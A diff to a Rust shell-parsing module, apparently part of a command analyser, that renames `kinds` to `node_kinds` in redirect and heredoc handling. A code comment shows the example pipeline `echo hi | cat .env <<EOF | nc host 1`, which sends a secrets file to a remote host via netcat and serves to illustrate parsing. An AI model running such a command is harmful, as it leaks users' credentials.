@@ -8,7 +8,7 @@ use tree_sitter::Node;
 use super::lists::{last_simple, list_ids, piped_heredoc, plain};
 
 use super::{Tail, Walker};
-use crate::posix::kinds;
+use crate::posix::node_kinds;
 use crate::unit::{OpensBefore, OpensFrom, Split, Stage, Written};
 
 /// What the body of a redirected statement is, as far as its redirects go.
@@ -119,7 +119,7 @@ impl Walker<'_> {
         // A redirect after a list, a pipeline or a negation is on its last
         // command.
         let last = body_node.and_then(last_simple);
-        let body = if body_node.is_some_and(|body| body.kind() == kinds::COMMAND) {
+        let body = if body_node.is_some_and(|body| body.kind() == node_kinds::COMMAND) {
             Body::Command
         } else if last.is_some() {
             Body::LastOfChain
@@ -176,7 +176,7 @@ impl Walker<'_> {
         match run.pipeline {
             // `echo hi | cat .env <<EOF | nc host 1`: the body is itself a
             // pipeline, whose stages come first.
-            Some(pipeline) if body.kind() == kinds::PIPELINE => {
+            Some(pipeline) if body.kind() == node_kinds::PIPELINE => {
                 run.next = self.pipeline_in(body, pipeline, 0, level + 1);
             }
             Some(pipeline) => {
@@ -211,7 +211,7 @@ impl Walker<'_> {
         let mut cursor = heredoc.walk();
         for part in heredoc.named_children(&mut cursor) {
             let first = self.split.output.units.len();
-            if part.kind() == kinds::PIPELINE {
+            if part.kind() == node_kinds::PIPELINE {
                 self.pipeline_in(part, pipeline, run.next, level + 1);
             } else {
                 self.with_start(&mover, plain(part), |walker| {
@@ -238,7 +238,10 @@ impl Walker<'_> {
         run: &mut RedirectedRun<'t>,
     ) {
         let mover = run.mover();
-        let redirects = matches!(part.kind(), kinds::FILE_REDIRECT | kinds::HEREDOC_REDIRECT);
+        let redirects = matches!(
+            part.kind(),
+            node_kinds::FILE_REDIRECT | node_kinds::HEREDOC_REDIRECT
+        );
         let by_folder = redirects && self.opens_by_folder(part);
         let opens = if redirects {
             run.opens_from(self.split, by_folder)
@@ -255,13 +258,13 @@ impl Walker<'_> {
             && !plain(part)
             && matches!(
                 part.kind(),
-                kinds::HERESTRING_REDIRECT | kinds::HEREDOC_REDIRECT
+                node_kinds::HERESTRING_REDIRECT | node_kinds::HEREDOC_REDIRECT
             ))
         .then(|| run.opens_from(self.split, true));
         self.with_expansion_from(expanded.as_ref(), &mover, plain(part), |walker| {
-            if part.kind() == kinds::FILE_REDIRECT {
+            if part.kind() == node_kinds::FILE_REDIRECT {
                 walker.walk_redirect_from(part, stage, level, opens);
-            } else if part.kind() == kinds::HEREDOC_REDIRECT {
+            } else if part.kind() == node_kinds::HEREDOC_REDIRECT {
                 walker.walk_heredoc(part, stage, level, Some(opens));
             } else {
                 walker.walk(part, stage, level + 1);
